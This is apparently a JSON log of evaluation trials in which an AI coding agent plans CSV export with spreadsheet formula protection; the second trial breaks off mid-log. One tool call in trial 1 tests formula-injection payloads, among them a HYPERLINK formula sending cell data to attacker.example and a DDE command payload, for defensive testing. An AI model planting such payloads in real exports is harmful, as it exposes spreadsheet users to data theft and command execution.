@@ -1,0 +1,649 @@
+[
+  {
+    "task": "plan-into-named-location",
+    "trial": 1,
+    "prompt": "Use the cng-plan skill. Plan adding CSV export to the reports module, alongside the existing PDF export. CSV must quote fields that contain commas.",
+    "duration_s": 544.9,
+    "final_output": "The plan is written and reviewed, and it needs your approval before anything is implemented.\n\n**Plan:** `<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/plans/csv-export/execplan.md` (the location `AGENTS.md` names; not committed)\n\n**Summary:** Add `to_csv(rows) -> bytes` to `src/reports/export.py` using Python's built-in `csv` module, which quotes any field containing a comma. `to_pdf` stays unchanged. Twelve new tests go in `tests/test_export.py`. I ran the plan's code exactly as written in a throwaway copy: all 13 tests pass, and the demo prints the expected output.\n\n**Security review:**\n\n| # | Severity | File | Lines | Vulnerability | Confidence |\n|---|----------|------|-------|---------------|------------|\n| 1 | \ud83d\udfe1 MEDIUM | plans/csv-export/execplan.md (planned `to_csv` in `src/reports/export.py`) | Plan of Work | Formula injection: text starting with `=`, `+`, `-` or `@` runs as a formula when the CSV is opened in a spreadsheet | 8/10 |\n\nThe plan already fixes this, so nothing else is needed.\n\n**What the reviews changed:**\n- **Formula protection:** text values and column names starting with those characters (or a tab or carriage return) get a leading `'`, so spreadsheets show them as text. Numbers are left alone.\n- **Generator input:** the first draft silently dropped every row when given a generator. The plan now copies the input to a list first.\n- **Proof the tests catch bugs:** a new step runs them against a placeholder `to_csv` and expects exactly 11 failures.\n- **Two edge cases now tested:** input with no keys, and a row with a single empty value.\n- **Not adopted:** extra quoting for semicolons, because the standard `csv` module can't do it without quoting every text value. The reason is recorded in the plan.\n\n**Decisions for you (the plan uses the first option unless you say otherwise):**\n1. **Formula protection:** on by default. The cost is that text like `\"-5\"` becomes `'-5`. The alternatives are a flag to turn it off, or no protection.\n2. **Encoding:** UTF-8 with no byte-order mark. Excel may garble accented text when the file is opened by double-click; the README will say so.\n3. **Rows with different keys:** they share one merged header, with empty cells where a key is missing, rather than raising an error.\n\nReply to approve the plan or change a decision. Implementation runs separately through `cng-implement`.",
+    "tool_calls": [
+      {
+        "name": "skill",
+        "command": "",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/.agents/skills/cng-plan/references/execplan.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/.agents/skills/cng-plan/references/review-briefs.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "git --no-pager log --oneline | head -20; echo ---; git status --short; echo ---; find . -path ./.git -prune -o -type f -print | grep -v '^./.agents/skills/cng-plan' | head -100",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "for f in AGENTS.md Makefile reports/__init__.py reports/pdf.py tests/test_pdf.py .gitignore; do echo \"=== $f\"; cat -n \"$f\"; done; ls -la plans; which python python3; python3 --version",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "ls -la; echo ---; stat -f '%N %HT %Y' plans plans/.gitkeep 2>&1; readlink plans; echo ---; git ls-files; echo ---; make verify 2>&1 | tail -5",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "for f in README.md src/__init__.py src/reports/__init__.py src/reports/export.py tests/__init__.py tests/test_export.py; do echo \"=== $f\"; cat -n \"$f\"; done; ls -la .agents .agents/skills; cat .agents/skills/cng-plan/README.md | head -60",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cd /tmp && python3 - <<'EOF'\nimport csv, io\ndef to_csv(rows):\n    if not rows: return b\"\"\n    fields = list(dict.fromkeys(k for r in rows for k in r))\n    buf = io.StringIO(newline=\"\")\n    w = csv.DictWriter(buf, fieldnames=fields, lineterminator=\"\\r\\n\", quoting=csv.QUOTE_MINIMAL)\n    w.writeheader(); w.writerows(rows)\n    return buf.getvalue().encode(\"utf-8\")\nprint(repr(to_csv([{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}])))\nprint(repr(to_csv([{\"name\": \"Smith, John\", \"total\": 3}])))\nprint(repr(to_csv([{\"name\": 'say \"hi\"', \"note\": \"line1\\nline2\", \"x\": None, \"y\": 1.5}])))\nprint(repr(to_csv([{\"a\": 1}, {\"b\": 2}])))\nprint(repr(to_csv([{\"a,b\": 1}])))\nprint(repr(to_csv([{\"n\": \"caf\u00e9\"}])))\nprint(repr(to_csv([{\"n\": \" lead\"}, {\"n\": \"\"}])))\nprint(repr(to_csv([])))\n# round trip\ndata = to_csv([{\"name\": \"Smith, John\", \"note\": 'He said \"x\"\\r\\nok', \"t\": 3}]).decode()\nprint(list(csv.reader(io.StringIO(data, newline=\"\"))))\ntry:\n    to_csv([{\"a\":1}, \"notadict\"])\nexcept Exception as e: print(type(e).__name__, e)\nEOF",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "date -u +%Y-%m-%dT%H:%MZ; git -C . rev-parse --show-toplevel",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "create",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/plans/csv-export/execplan.md",
+        "agent": null,
+        "success": false
+      },
+      {
+        "name": "bash",
+        "command": "mkdir -p plans/csv-export",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cd /tmp && cat > /tmp/proto_export.py <<'EOF'\nimport csv, io\ndef to_csv(rows):\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    buffer = io.StringIO(newline=\"\")\n    writer = csv.DictWriter(buffer, fieldnames=fieldnames, lineterminator=\"\\r\\n\")\n    writer.writeheader()\n    writer.writerows(rows)\n    return buffer.getvalue().encode(\"utf-8\")\nEOF\npython3 -c '\nimport sys; sys.path.insert(0,\"/tmp\"); from proto_export import to_csv\nprint(repr(to_csv([{\"x\": None}])))\nprint(repr(to_csv([{\"x\": None, \"y\": 1}])))\nprint(repr(to_csv([{\"last, first\": \"x\"}])))\nprint(repr(to_csv([{\"note\": \"say \\\"hi\\\"\", \"text\": \"line1\\nline2\"}])))\nprint(repr(to_csv([{}])), repr(to_csv([{}, {}])))\nprint(repr(to_csv([{\"a\": 1}, {}])))\n'\npython3 -c 'import sys; sys.path.insert(0,\"/tmp\"); from proto_export import to_csv; sys.stdout.buffer.write(to_csv([{\"name\": \"Smith, John\", \"total\": 3}, {\"name\": \"b\", \"total\": 2}]))' | od -c | head -5\npython3 -c 'import sys; sys.path.insert(0,\"/tmp\"); from proto_export import to_csv; sys.stdout.buffer.write(to_csv([{\"name\": \"Smith, John\", \"total\": 3}, {\"name\": \"b\", \"total\": 2}]))'",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "tmp=$(mktemp -d) && cp -R src tests Makefile \"$tmp\"/ && cd \"$tmp\" && sed -i '' 's/from src.reports.export import to_pdf/from src.reports.export import to_csv, to_pdf/' tests/test_export.py && make verify 2>&1 | tail -15; echo \"exit=$?\"; cd / && rm -rf \"$tmp\"",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "create",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/plans/csv-export/execplan.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "task",
+        "command": "",
+        "path": "",
+        "agent": "rubber-duck",
+        "success": true
+      },
+      {
+        "name": "task",
+        "command": "",
+        "path": "",
+        "agent": "security-review",
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/plans/csv-export/execplan.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cd <tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws && git --no-pager status && git --no-pager log --oneline -5; cat AGENTS.md Makefile README.md src/reports/export.py tests/test_export.py; ls -R src tests plans",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/plans/csv-export/execplan.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/AGENTS.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/src/reports/export.py",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/tests/test_export.py",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/Makefile",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/README.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cd /tmp && python3 -B - <<'EOF'\nimport csv, io\ndef to_csv(rows):\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    buffer = io.StringIO(newline=\"\")\n    writer = csv.DictWriter(buffer, fieldnames=fieldnames, lineterminator=\"\\r\\n\")\n    writer.writeheader()\n    writer.writerows(rows)\n    return buffer.getvalue().encode(\"utf-8\")\nprint(to_csv([{\"name\": '=HYPERLINK(\"https://attacker.example/?d=\"&B2&C2,\"Details\")', \"total\": 3}]))\nprint(to_csv([{\"name\": \"=cmd|' /C calc'!A0\", \"total\": \"@SUM(1+1)*cmd|' /C calc'!A0\"}]))\nprint(to_csv([{\"=1+1\": \"+1+1\", \"x\": \"-2+3\", \"y\": \"\\t=1+1\"}]))\nprint(to_csv([{\"name\": \"foo;=1+1\", \"total\": 1}]))\nEOF",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cd \"<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws\" && git --no-pager log --oneline -5 && git status --short && ls -la src/reports tests && python3 --version",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cd \"<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws\" && PYTHONDONTWRITEBYTECODE=1 python3 -B -c \"from src.reports.export import to_csv\" 2>&1 | tail -3",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "python3 -B - <<'EOF'\nimport csv, io\ndef to_csv(rows):\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    buffer = io.StringIO(newline=\"\")\n    writer = csv.DictWriter(buffer, fieldnames=fieldnames, lineterminator=\"\\r\\n\")\n    writer.writeheader()\n    writer.writerows(rows)\n    return buffer.getvalue().encode(\"utf-8\")\n\ncases = [\n [{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}],\n [{\"name\": \"Smith, John\", \"total\": 3}],\n [{\"last, first\": \"x\"}],\n [{\"note\": 'say \"hi\"', \"text\": \"line1\\nline2\"}],\n [{\"a\": 1}, {\"b\": 2}],\n [{\"x\": None, \"y\": 1}],\n [{\"n\": \"caf\u00e9\"}],\n [],\n [{\"x\": None}],\n [{\"a\": 1}, {}],\n [{}], [{},{}],\n [{\"f\": \"=1+2\"}, {\"f\": \"@SUM(A1)\"}, {\"f\": \"-3\"}],\n [{\"s\": \" lead\"}],\n [{1: \"int key\"}],\n [{\"v\": 0.1+0.2, \"b\": True}],\n]\nfor c in cases:\n    print(repr(c), \"->\", to_csv(c))\n# round trip\nt = to_csv([{\"name\": \"Smith, John\", \"note\": 'He said \"x\"\\r\\nok', \"t\": 3}]).decode(\"utf-8\")\nprint(list(csv.reader(io.StringIO(t, newline=\"\"))))\n# generator input\nprint(\"gen:\", to_csv(r for r in [{\"a\": 1}, {\"a\": 2}]))\n# expected bytes checks\nassert to_csv([{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}]) == b\"name,total\\r\\na,1\\r\\nb,2\\r\\n\"\nassert to_csv([{\"name\": \"Smith, John\", \"total\": 3}]) == b'name,total\\r\\n\"Smith, John\",3\\r\\n'\nassert to_csv([{\"last, first\": \"x\"}]) == b'\"last, first\"\\r\\nx\\r\\n'\nassert to_csv([{\"note\": 'say \"hi\"', \"text\": \"line1\\nline2\"}]) == b'note,text\\r\\n\"say \"\"hi\"\"\",\"line1\\nline2\"\\r\\n'\nassert to_csv([{\"a\": 1}, {\"b\": 2}]) == b\"a,b\\r\\n1,\\r\\n,2\\r\\n\"\nassert to_csv([{\"x\": None, \"y\": 1}]) == b\"x,y\\r\\n,1\\r\\n\"\nassert to_csv([]) == b\"\"\nassert to_csv([{\"n\": \"caf\u00e9\"}]) == \"n\\r\\ncaf\u00e9\\r\\n\".encode(\"utf-8\")\nprint(\"all plan asserts ok\")\nEOF",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cd \"<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws\" && printf 'name,total\\r\\n\"Smith, John\",3\\r\\nb,2\\r\\n' | od -c | head -5; make -n verify; make --version | head -1",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cd \"<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws\" && PYTHONDONTWRITEBYTECODE=1 python3 -B - <<'EOF' 2>&1 | tail -15\nimport sys, os, importlib.abc, importlib.util, unittest\nreal = os.path.realpath(\"tests/test_export.py\")\nsrc = open(real).read().replace(\"from src.reports.export import to_pdf\", \"import csv\\nimport io\\nfrom src.reports.export import to_csv, to_pdf\")\nclass F(importlib.abc.MetaPathFinder, importlib.abc.Loader):\n    def find_spec(self, name, path, target=None):\n        if name == \"test_export\":\n            return importlib.util.spec_from_loader(name, self, origin=real)\n    def create_module(self, spec): return None\n    def exec_module(self, mod):\n        mod.__file__ = real\n        exec(compile(src, real, \"exec\"), mod.__dict__)\nsys.meta_path.insert(0, F())\nunittest.main(module=None, argv=[\"x\", \"discover\", \"-s\", \"tests\", \"-v\"])\nEOF",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "set -e; tmp=$(mktemp -d); echo \"$tmp\" > /tmp/cngtmp; cp -R src tests Makefile \"$tmp\"/; cd \"$tmp\"\ncat > src/reports/export.py <<'EOF'\n\"\"\"Export report rows.\"\"\"\n\nimport csv\nimport io\nfrom decimal import Decimal\n\n\ndef to_pdf(rows: list[dict]) -> bytes:\n    \"\"\"Render rows as a minimal PDF-like document, one line per row.\"\"\"\n    lines = [\"%PDF-fake\"] + [\", \".join(f\"{key}={value}\" for key, value in row.items()) for row in rows]\n    return \"\\n\".join(lines).encode()\n\n\n_FORMULA_PREFIXES = (\"=\", \"+\", \"-\", \"@\", \"\\t\", \"\\r\")\n\n\ndef _csv_cell(value) -> str:\n    # Spreadsheets run text starting with these characters as a formula, so prefix it with a quote.\n    if value is None:\n        return \"\"\n    if isinstance(value, (int, float, Decimal)):\n        return str(value)\n    text = str(value)\n    if text.startswith(_FORMULA_PREFIXES):\n        return \"'\" + text\n    return text\n\n\ndef to_csv(rows: list[dict]) -> bytes:\n    \"\"\"Render rows as CSV: a header row, then one line per row.\n\n    Fields that contain a comma, a double quote, or a line break are quoted.\n    Text that starts with =, +, -, @, a tab, or a carriage return gets a leading\n    single quote so spreadsheet programs show it instead of running it as a formula.\n    \"\"\"\n    rows = list(rows)\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    buffer = io.StringIO(newline=\"\")\n    writer = csv.writer(buffer, lineterminator=\"\\r\\n\")\n    writer.writerow([_csv_cell(key) for key in fieldnames])\n    for row in rows:\n        writer.writerow([_csv_cell(row.get(key)) for key in fieldnames])\n    return buffer.getvalue().encode(\"utf-8\")\nEOF\npython3 - <<'EOF'\nfrom decimal import Decimal\nfrom src.reports.export import to_csv\ncases = [\n [{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}],\n [{\"name\": \"Smith, John\", \"total\": 3}],\n [{\"last, first\": \"x\"}],\n [{\"note\": 'say \"hi\"', \"text\": \"line1\\nline2\"}],\n [{\"a\": 1}, {\"b\": 2}], [{\"x\": None, \"y\": 1}], [{\"x\": None}], [], [{}], [{\"n\": \"caf\u00e9\"}],\n [{\"f\": \"=1+1\"}, {\"f\": \"+1\"}, {\"f\": \"-2+3\"}, {\"f\": \"@SUM(A1)\"}, {\"f\": \"\\t=1\"}, {\"f\": \"\\r=1\"}, {\"f\": \"-5\"}],\n [{\"=1+1\": \"x\"}],\n [{\"n\": -5, \"f\": -1.5, \"d\": Decimal(\"-2.50\"), \"b\": True}],\n [{\"name\": \"Smith, John\", \"note\": 'He said \"x\"\\r\\nok', \"t\": 3}],\n]\nfor c in cases: print(c, \"->\", repr(to_csv(c)))\nprint(repr(to_csv(r for r in [{\"a\": 1}, {\"a\": 2}])))\nimport csv, io\nt = to_csv([{\"name\": \"Smith, John\", \"note\": 'He said \"x\"\\r\\nok', \"t\": 3}]).decode()\nprint(list(csv.reader(io.StringIO(t, newline=\"\"))))\nEOF",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "set -e; tmp=$(cat /tmp/cngtmp); cd \"$tmp\"\ncat > tests/test_export.py <<'EOF'\nimport csv\nimport io\nimport unittest\nfrom decimal import Decimal\n\nfrom src.reports.export import to_csv, to_pdf\n\n\nclass ToPdf(unittest.TestCase):\n    def test_renders_one_line_per_row(self):\n        doc = to_pdf([{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}]).decode()\n        self.assertEqual(doc.splitlines(), [\"%PDF-fake\", \"name=a, total=1\", \"name=b, total=2\"])\n\n\nclass ToCsv(unittest.TestCase):\n    def test_writes_header_then_one_line_per_row(self):\n        self.assertEqual(to_csv([{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}]), b\"name,total\\r\\na,1\\r\\nb,2\\r\\n\")\n\n    def test_quotes_value_containing_comma(self):\n        self.assertEqual(to_csv([{\"name\": \"Smith, John\", \"total\": 3}]), b'name,total\\r\\n\"Smith, John\",3\\r\\n')\n\n    def test_quotes_column_name_containing_comma(self):\n        self.assertEqual(to_csv([{\"last, first\": \"x\"}]), b'\"last, first\"\\r\\nx\\r\\n')\n\n    def test_escapes_quotes_and_line_breaks(self):\n        self.assertEqual(to_csv([{\"note\": 'say \"hi\"', \"text\": \"line1\\nline2\"}]), b'note,text\\r\\n\"say \"\"hi\"\"\",\"line1\\nline2\"\\r\\n')\n\n    def test_round_trips_through_csv_reader(self):\n        text = to_csv([{\"name\": \"Smith, John\", \"note\": 'He said \"x\"\\r\\nok', \"t\": 3}]).decode(\"utf-8\")\n        self.assertEqual(list(csv.reader(io.StringIO(text, newline=\"\"))), [[\"name\", \"note\", \"t\"], [\"Smith, John\", 'He said \"x\"\\r\\nok', \"3\"]])\n\n    def test_uneven_rows_share_one_header(self):\n        self.assertEqual(to_csv([{\"a\": 1}, {\"b\": 2}]), b\"a,b\\r\\n1,\\r\\n,2\\r\\n\")\n        self.assertEqual(to_csv([{\"x\": None, \"y\": 1}]), b\"x,y\\r\\n,1\\r\\n\")\n        self.assertEqual(to_csv([{\"x\": None}]), b'x\\r\\n\"\"\\r\\n')\n\n    def test_no_columns_give_empty_output(self):\n        self.assertEqual(to_csv([]), b\"\")\n        self.assertEqual(to_csv([{}]), b\"\")\n\n    def test_encodes_utf8(self):\n        self.assertEqual(to_csv([{\"n\": \"caf\u00e9\"}]), \"n\\r\\ncaf\u00e9\\r\\n\".encode(\"utf-8\"))\n\n    def test_accepts_any_iterable_of_rows(self):\n        self.assertEqual(to_csv(row for row in [{\"a\": 1}, {\"a\": 2}]), b\"a\\r\\n1\\r\\n2\\r\\n\")\n\n    def test_neutralizes_text_that_spreadsheets_run_as_formulas(self):\n        rows = [{\"f\": \"=1+1\"}, {\"f\": \"+1\"}, {\"f\": \"-2+3\"}, {\"f\": \"@SUM(A1)\"}, {\"f\": \"\\t=1\"}, {\"f\": \"\\r=1\"}, {\"f\": \"-5\"}]\n        self.assertEqual(to_csv(rows), b\"f\\r\\n'=1+1\\r\\n'+1\\r\\n'-2+3\\r\\n'@SUM(A1)\\r\\n'\\t=1\\r\\n\\\"'\\r=1\\\"\\r\\n'-5\\r\\n\")\n\n    def test_neutralizes_formula_in_column_name(self):\n        self.assertEqual(to_csv([{\"=1+1\": \"x\"}]), b\"'=1+1\\r\\nx\\r\\n\")\n\n    def test_keeps_numbers_unchanged(self):\n        self.assertEqual(to_csv([{\"n\": -5, \"f\": -1.5, \"d\": Decimal(\"-2.50\")}]), b\"n,f,d\\r\\n-5,-1.5,-2.50\\r\\n\")\nEOF\nmake verify 2>&1 | tail -18\ncp src/reports/export.py /tmp/cng_real_export.py\npython3 - <<'EOF'\np=\"src/reports/export.py\"; s=open(p).read()\ni=s.index(\"_FORMULA_PREFIXES\"); s=s[:i]+\"def to_csv(rows):\\n    return b\\\"\\\"\\n\"; open(p,\"w\").write(s)\nEOF\necho \"===== STUB\"; make verify 2>&1 | grep -E '^(test_|Ran|FAILED|OK)' ; true",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "tmp=$(cat /tmp/cngtmp); cd \"$tmp\"\npython3 - <<'EOF'\np=\"src/reports/export.py\"; s=open(p).read()\ni=s.index(\"def to_csv\"); s=s[:i]+'''def to_csv(rows):\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    buffer = io.StringIO(newline=\"\")\n    writer = csv.DictWriter(buffer, fieldnames=fieldnames, lineterminator=\"\\\\r\\\\n\")\n    writer.writeheader()\n    writer.writerows(rows)\n    return buffer.getvalue().encode(\"utf-8\")\n'''; open(p,\"w\").write(s)\nEOF\nmake verify 2>&1 | grep -E '(FAIL|ERROR|^Ran|^OK)'; cd /; rm -rf \"$tmp\" /tmp/cngtmp /tmp/cng_real_export.py /tmp/proto_export.py; cd - >/dev/null; git status --short",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "git status --short; date -u +%Y-%m-%dT%H:%MZ; rm plans/csv-export/execplan.md",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "create",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-named-location/trial-1/ws/plans/csv-export/execplan.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "set -e; repo=$(pwd); tmp=$(mktemp -d); cp -R src tests Makefile \"$tmp\"/; cd \"$tmp\"\npython3 - \"$repo/plans/csv-export/execplan.md\" <<'EOF'\nimport sys, re\ntext = open(sys.argv[1]).read()\nlines = text.splitlines()\ndef block_after(marker):\n    i = next(n for n, l in enumerate(lines) if marker in l)\n    j = i + 1\n    while not lines[j].startswith(\"    \"): j += 1\n    out = []\n    while j < len(lines) and (lines[j].startswith(\"    \") or lines[j] == \"\"):\n        out.append(lines[j][4:] if lines[j] else \"\"); j += 1\n    return \"\\n\".join(out).rstrip() + \"\\n\"\nimports = block_after(\"change the imports at the top to these\")\ncls = block_after(\"with the following twelve tests\")\nimpl = block_after(\"Replace the whole of `src/reports/export.py` with the following\")\nold = open(\"tests/test_export.py\").read()\nbody = old.split(\"\\n\\n\\n\", 1)[1]\nopen(\"tests/test_export.py\", \"w\").write(imports + \"\\n\\n\" + body.rstrip() + \"\\n\\n\\n\" + cls)\nopen(\"src/reports/export.py\", \"w\").write(impl)\nEOF\nmake verify 2>&1 | tail -4\npython3 -c 'import sys; from src.reports.export import to_csv; sys.stdout.buffer.write(to_csv([{\"name\": \"Smith, John\", \"total\": 3}, {\"name\": \"=HYPERLINK(1)\", \"total\": -2}]))'\ncd /; rm -rf \"$tmp\"; cd \"$repo\"; rm -rf src/__pycache__ src/reports/__pycache__ tests/__pycache__; git status --short",
+        "path": "",
+        "agent": null,
+        "success": true
+      }
+    ],
+    "skill_invocations": [
+      {
+        "name": "cng-plan"
+      }
+    ],
+    "command_invocations": [],
+    "usage": {
+      "premium_requests": 15,
+      "duration_ms": 538083
+    }
+  },
+  {
+    "task": "plan-into-session-folder",
+    "trial": 1,
+    "prompt": "Use the cng-plan skill. Plan adding CSV export to the reports module, alongside the existing PDF export. CSV must quote fields that contain commas.",
+    "duration_s": 943.8,
+    "final_output": "The plan is written and reviewed, and is waiting for your approval. No product code was changed.\n\n**Plan:** `~/.copilot/session-state/<session>/files/plans/reports-csv-export/execplan.md`\n\nIt adds `to_csv(rows)` next to `to_pdf` in `src/reports/export.py`, using Python's built-in `csv` module. Fields containing commas, quotes or line breaks are wrapped in double quotes, there is a header row, and output is UTF-8 bytes. There are three milestones: CSV export, spreadsheet-formula protection, and the README. I followed the whole plan in a throwaway copy of the repo: `make verify` went 12/12, then 19/19.\n\n**What the reviews changed:**\n- Passing a generator would have silently dropped every row; the function now copies its input first.\n- Rows with no keys now return empty bytes instead of blank lines.\n- The \"tests fail first\" check now runs against a stub that never quotes, so it proves the quoting tests work.\n- Formula protection was added (Milestone 2), then hardened against the two bypasses in the table below.\n- The final `git` check now shows stray new files, and the steps for skipping Milestone 2 are complete.\n\n**Security findings (all folded into the plan):**\n\n| # | Severity | File | Lines | Vulnerability | Confidence |\n|---|----------|------|-------|---------------|------------|\n| 1 | \ud83d\udfe1 MEDIUM | execplan.md | 398-430 | Spreadsheet formula injection (cells starting with `=`, `+`, `-`, `@`) | 8/10 |\n| 2 | \ud83d\udfe1 MEDIUM | execplan.md | 398-405 | Bypass in regions where Excel splits cells on `;` | 8/10 |\n| 3 | \u26aa LOW | execplan.md | 398-405 | Bypass through non-text values whose text is a formula | 7/10 |\n\n**Decisions for you:**\n1. **Keep Milestone 2?** You only asked for comma quoting. I recommend keeping it, on by default, with `spreadsheet_safe=False` to turn it off. The cost: text like `\"-5\"` or `\"+44\u2026\"` gains a leading `'`. Skipping it is fully written up in the plan.\n2. If you keep it, should it be on by default or opt-in?\n\nReply \"approve\" (with your Milestone 2 choice) to proceed with `cng-implement`.",
+    "tool_calls": [
+      {
+        "name": "skill",
+        "command": "",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-session-folder/trial-1/ws/.agents/skills/cng-plan/references/execplan.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "view",
+        "command": "",
+        "path": "<tmp>/T/cng-eval-ixhv5qx3/plan-into-session-folder/trial-1/ws/.agents/skills/cng-plan/references/review-briefs.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "git --no-pager log --oneline | head -20; git status --short; find . -path ./.git -prune -o -type f -print | grep -v '^./.agents' | head -100",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "for f in Makefile tests/__init__.py tests/test_export.py README.md AGENTS.md src/__init__.py src/reports/__init__.py src/reports/export.py; do echo \"=== $f\"; cat -A \"$f\" | head -0; cat \"$f\"; done; ls -la; ls -la .agents .agents/skills; cat .gitignore 2>/dev/null",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "python3 --version; make verify 2>&1 | tail -8; git ls-files; python3 - <<'EOF'\nimport csv, io\nrows=[{\"name\":\"Acme, Inc.\",\"total\":3},{\"name\":'say \"hi\"',\"total\":None},{\"name\":\"line\\nbreak\",\"total\":-1},{\"name\":\"=1+1\",\"total\":2}]\nbuf=io.StringIO(newline=\"\") if False else io.StringIO()\nw=csv.DictWriter(buf, fieldnames=[\"name\",\"total\"])\nw.writeheader(); w.writerows(rows)\nprint(repr(buf.getvalue()))\nprint(list(csv.reader(io.StringIO(buf.getvalue(), newline=\"\"))))\nEOF",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cd /tmp && python3 - <<'EOF'\nimport csv, io\ndef to_csv(rows):\n    if not rows:\n        return b\"\"\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    buffer = io.StringIO()\n    writer = csv.DictWriter(buffer, fieldnames=fieldnames, restval=\"\", lineterminator=\"\\r\\n\", quoting=csv.QUOTE_MINIMAL)\n    writer.writeheader()\n    writer.writerows(rows)\n    return buffer.getvalue().encode(\"utf-8\")\nprint(to_csv([{\"name\": \"Acme, Inc.\", \"total\": 3}]))\nprint(to_csv([{\"name\":\"a\",\"total\":1},{\"name\":\"b\",\"total\":2}]))\nprint(to_csv([{\"name\":'say \"hi\"'},{\"name\":\"line\\nbreak\"}]))\nprint(to_csv([]))\nprint(to_csv([{\"a\":1},{\"b\":2}]))\nprint(to_csv([{\"x,y\":None}]))\nprint(to_csv([{\"city\":\"Z\u00fcrich, CH\"}]))\nEOF",
